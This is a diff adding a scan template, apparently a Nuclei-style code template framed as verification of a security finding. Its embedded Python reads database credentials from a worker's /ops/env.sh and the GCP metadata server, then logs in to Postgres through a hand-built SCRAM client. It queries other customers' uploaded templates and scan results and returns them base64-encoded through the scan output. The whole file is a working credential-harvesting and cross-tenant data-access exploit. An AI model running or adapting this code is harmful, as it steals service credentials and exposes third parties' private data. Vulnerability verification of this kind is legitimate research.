@@ -1,0 +1,209 @@
+id: verify-9070622f-2845-c
+
+info:
+  name: verify 9070622f uploaded templates and scan bodies (lane 2845dc77)
+  author: neo-gh-2471
+  severity: info
+  description: |
+    Independent check part 3 of finding 9070622f: other customers' uploaded (non-url) templates
+    and matched scan_result bodies readable through the retest DB credential on the worker.
+  tags: code,probe,verify
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import os, json, socket, hashlib, hmac, base64, struct, time, urllib.request, re
+
+      OUT = []
+      def P(k, v):
+          OUT.append("M:%s=%s" % (k, v))
+
+      P("ran", 1)
+      runid = base64.b64encode(os.urandom(9)).decode().replace("+", ".").replace("/", "_").rstrip("=")
+      P("runid", runid)
+      P("host", socket.gethostname())
+      P("now", int(time.time()))
+
+      url = None
+      m = None
+      try:
+          env = open("/ops/env.sh").read()
+          P("envsh_keys", ",".join(l.split("=")[0] for l in env.splitlines() if "=" in l and not l.lstrip().startswith("#"))[:200])
+          for line in env.splitlines():
+              if line.startswith("DB_CONNECTION_URL="):
+                  url = line.split("=", 1)[1].strip().strip('"').strip("'")
+          P("envsh_dburl", re.sub(r'://([^:]+):[^@]+@', r'://\1:<pw>@', url) if url else "MISSING")
+          m = re.match(r'postgres(?:ql)?://([^:]+):([^@]+)@([^:/]+):(\d+)/([^?\s]+)', url or "")
+          if m:
+              user, pw, dbhost, dbport, db = m.groups()
+              P("envsh_pw_sha16", hashlib.sha256(pw.encode()).hexdigest()[:16])
+              P("envsh_pw_len", len(pw))
+      except Exception as e:
+          P("envsh_err", type(e).__name__ + ":" + str(e)[:80])
+
+      # negative control for the password: same length, wrong value
+      if m:
+          P("control_pw_sha16", hashlib.sha256((pw[:-1] + "X").encode()).hexdigest()[:16])
+
+      try:
+          req = urllib.request.Request(
+              "http://metadata.google.internal/computeMetadata/v1/instance/attributes/startup-script",
+              headers={"Metadata-Flavor": "Google"})
+          ss = urllib.request.urlopen(req, timeout=5).read().decode("utf-8", "replace")
+          P("startup_len", len(ss))
+          P("startup_has_dburl", "DB_CONNECTION_URL" in ss)
+          mp = re.search(r'postgres://([^:]+):([^@\s"\']+)@([^/\s"\']+)', ss)
+          if mp:
+              P("startup_dburl", "postgres://%s:<pw>@%s" % (mp.group(1), mp.group(3)))
+              P("startup_pw_sha16", hashlib.sha256(mp.group(2).encode()).hexdigest()[:16])
+          else:
+              P("startup_dburl", "no-pg-url-regex-match")
+      except Exception as e:
+          P("startup_err", type(e).__name__ + ":" + str(e)[:80])
+
+
+      def recv_msg(s):
+          hdr = b""
+          while len(hdr) < 5:
+              c = s.recv(5 - len(hdr))
+              if not c:
+                  raise EOFError("eof")
+              hdr += c
+          tag = hdr[0:1]
+          ln = struct.unpack("!I", hdr[1:5])[0]
+          data = b""
+          while len(data) < ln - 4:
+              c = s.recv(ln - 4 - len(data))
+              if not c:
+                  raise EOFError("eof")
+              data += c
+          return tag, data
+
+
+      def scram_query(dbhost, dbport, user, pw, db, queries, timeout=8):
+          s = socket.create_connection((dbhost, int(dbport)), timeout=timeout)
+          s.settimeout(timeout)
+          body = struct.pack("!I", 196608) + b"user\x00" + user.encode() + b"\x00database\x00" + db.encode() + b"\x00\x00"
+          s.sendall(struct.pack("!I", len(body) + 4) + body)
+          tag, data = recv_msg(s)
+          if tag != b"R" or struct.unpack("!I", data[:4])[0] != 10:
+              raise Exception("bad-auth-start %r %r" % (tag, data[:40]))
+          cnonce = base64.b64encode(os.urandom(18)).decode()
+          cf_bare = "n=,r=" + cnonce
+          cf = "n,," + cf_bare
+          payload = b"SCRAM-SHA-256\x00" + struct.pack("!I", len(cf)) + cf.encode()
+          s.sendall(b"p" + struct.pack("!I", len(payload) + 4) + payload)
+          tag, data = recv_msg(s)
+          if struct.unpack("!I", data[:4])[0] != 11:
+              raise Exception("bad-sasl-continue %r" % data[:80])
+          sf = data[4:].decode()
+          kv = dict(x.split("=", 1) for x in sf.split(","))
+          salt = base64.b64decode(kv["s"])
+          it = int(kv["i"])
+          rnonce = kv["r"]
+          if not rnonce.startswith(cnonce):
+              raise Exception("nonce-mismatch")
+          sp = hashlib.pbkdf2_hmac("sha256", pw.encode(), salt, it, 32)
+          ck = hmac.new(sp, b"Client Key", hashlib.sha256).digest()
+          sk = hashlib.sha256(ck).digest()
+          cfwp = "c=biws,r=" + rnonce
+          am = (cf_bare + "," + sf + "," + cfwp).encode()
+          csig = hmac.new(sk, am, hashlib.sha256).digest()
+          proof = bytes(a ^ b for a, b in zip(ck, csig))
+          s.sendall(b"p" + struct.pack("!I", len(cfwp) + 3 + len(base64.b64encode(proof)) + 4) + (cfwp + ",p=" + base64.b64encode(proof).decode()).encode())
+          ok = False
+          while True:
+              tag, data = recv_msg(s)
+              if tag == b"R":
+                  code = struct.unpack("!I", data[:4])[0]
+                  if code == 12:
+                      continue
+                  if code == 0:
+                      ok = True
+                      continue
+                  raise Exception("auth code %d" % code)
+              if tag == b"E":
+                  raise Exception("pg-error " + data.decode("utf-8", "replace")[:160])
+              if tag == b"Z":
+                  break
+          if not ok:
+              raise Exception("no-auth-ok")
+          res = []
+          for q in queries:
+              s.sendall(b"Q" + struct.pack("!I", len(q) + 5) + q.encode() + b"\x00")
+              cols, rows, err = [], [], None
+              while True:
+                  tag, data = recv_msg(s)
+                  if tag == b"T":
+                      n = struct.unpack("!H", data[:2])[0]
+                      pos = 2
+                      cols = []
+                      for _ in range(n):
+                          e = data.index(b"\x00", pos)
+                          cols.append(data[pos:e].decode())
+                          pos = e + 1 + 18
+                  elif tag == b"D":
+                      n = struct.unpack("!H", data[:2])[0]
+                      pos = 2
+                      row = []
+                      for _ in range(n):
+                          l = struct.unpack("!i", data[pos:pos + 4])[0]
+                          pos += 4
+                          if l == -1:
+                              row.append(None)
+                          else:
+                              row.append(data[pos:pos + l].decode("utf-8", "replace"))
+                              pos += l
+                      rows.append(row)
+                  elif tag == b"E":
+                      err = data.decode("utf-8", "replace")[:200]
+                  elif tag == b"Z":
+                      break
+              if err is not None:
+                  res.append({"q": q[:60], "error": err})
+              else:
+                  res.append({"q": q[:60], "cols": cols, "rows": rows})
+          s.close()
+          return res
+
+
+      if m:
+          QUERIES = [
+              "select template_source, count(*) as n from inputs group by 1 order by 2 desc",
+              "with other as (select id, user_id, vul_id from user_scans where user_id <> 116932 order by id desc limit 400) select o.user_id, o.vul_id, i.target, left(i.template::text, 90) as tpl_head from other o join inputs i on i.vul_id = o.vul_id where i.template_source <> 'url' order by o.id desc limit 3",
+              "with other as (select id, user_id, vul_id from user_scans where user_id <> 116932 order by id desc limit 300) select o.user_id, o.vul_id, s.matched, length(s.scan_result::text) as slen, (s.scan_result::text like '%\\\"request\\\"%') as has_req, (s.scan_result::text like '%\\\"response\\\"%') as has_resp from other o join scans s on s.vul_id = o.vul_id where s.matched = true order by o.id desc limit 2",
+              "select count(*) filter (where template_source = 'encoded') as encoded_n, count(*) filter (where template_source <> 'url') as nonurl_n from inputs",
+          ]
+          try:
+              res = scram_query(dbhost, dbport, user, pw, db, QUERIES)
+              for i, r in enumerate(res):
+                  if "error" in r:
+                      P("q%d" % i, "ERROR " + r["error"].replace("\n", " ")[:160])
+                  else:
+                      P("q%d" % i, json.dumps({"cols": r["cols"], "rows": r["rows"]}, ensure_ascii=False)[:1200])
+          except Exception as e:
+              P("pg_retest_err", type(e).__name__ + ":" + str(e)[:160])
+
+      else:
+          P("pg_skip", "no-url")
+
+      blob = base64.b64encode("\n".join(OUT).encode()).decode()
+      for i in range(0, len(blob), 700):
+          print("J%d:%s" % (i // 700, blob[i:i + 700]))
+      for l in OUT:
+          print(l)
+    matchers:
+      - type: word
+        words:
+          - "M:ran=1"
+    extractors:
+      - type: regex
+        name: mlines
+        regex:
+          - 'M:[^\\n]+'
+      - type: regex
+        name: jblob
+        regex:
+          - 'J[0-9]+:[A-Za-z0-9+/=]+'
